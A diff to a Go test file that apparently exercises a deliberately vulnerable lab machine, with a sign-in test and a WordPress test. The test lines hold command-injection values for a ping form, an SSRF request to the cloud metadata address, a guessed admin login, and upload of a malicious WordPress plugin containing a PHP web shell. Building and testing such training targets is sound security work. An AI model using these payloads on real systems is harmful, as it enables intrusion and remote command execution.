@@ -174,11 +174,11 @@ func TestSignIn(t *testing.T) {
 	b := openAs(t, m, 80)
 	o := newSite(b.d, false).own
 	b.check(b.get("/login"), 200, "password")
+	away := 302
+	if m.Story.HasOn("nextjs", 80) { // whose middleware keeps the method
+		away = 307
+	}
 	for _, c := range []string{o.Cookie + "=1", o.Cookie + "=" + strings.Repeat("a", 48), o.Cookie + "="} {
-		away := 302
-		if m.Story.HasOn("nextjs", 80) { // whose middleware keeps the method
-			away = 307
-		}
 		b.check(b.get(o.Dash[0], "Cookie", c), away, "Location: /login")
 	}
 	r := b.check(b.do("POST", "/login", "username=admin&password=hunter2"), 302, "Location: "+o.Dash[0])
@@ -193,7 +193,7 @@ func TestSignIn(t *testing.T) {
 	b.check(b.do("POST", o.Ping[0], "host="+url.QueryEscape("127.0.0.1; id"), cookie...), 200, www)
 	b.check(b.do("POST", o.Ping[0], "host="+url.QueryEscape(";echo pwned > /tmp/mark"), cookie...), 200)
 	b.check(b.do("POST", o.Ping[0], "host="+url.QueryEscape(";cat /tmp/mark"), cookie...), 200, "pwned") // files stay
-	b.check(b.do("POST", o.Ping[0], "host=;id"), 302)
+	b.check(b.do("POST", o.Ping[0], "host=;id"), away)
 	b.check(b.get(o.Fetch[0]+"?url=http://169.254.169.254/latest/meta-data/", cookie...), 502) // it is in a rack, not in a cloud
 	b.check(b.get(o.Fetch[0]+"?url=http://203.0.113.80/", cookie...), 502)
 
@@ -384,7 +384,7 @@ func TestWordPress(t *testing.T) {
 	b.check(b.get("/"), 200, `content="WordPress `+wpVersion(b.d.Machine)+`"`, b.d.Machine.Story.Title("blog")[:3])
 	b.check(b.get("/wp-json/wp/v2/users"), 200, secretsOf(b.d.Machine).admin)
 	b.check(b.get("/wp-admin/", "Cookie", "wordpress_logged_in_x=1"), 302, "wp-login.php?redirect_to=")
-	in := b.do("POST", "/wp-login.php", "log=admin&pwd=admin").cookie("wordpress_logged_in_")
+	in, _ := b.wpGuess("admin")
 	b.check(b.get("/wp-admin/", in...), 200, "WordPress "+wpVersion(b.d.Machine)+" running ")
 	form, h := fileForm("pluginzip", "zq.zip", zipOf("zq/zq.php", "<?php /* Plugin Name: zq */ file_put_contents(__DIR__.'/on.txt','x');", "zq/sh.php", "<?php system($_GET['c']);"))
 	r := b.check(b.do("POST", "/wp-admin/update.php?action=upload-plugin", form, append(h, in...)...), 200, "Plugin installed successfully.", "plugin=zq")
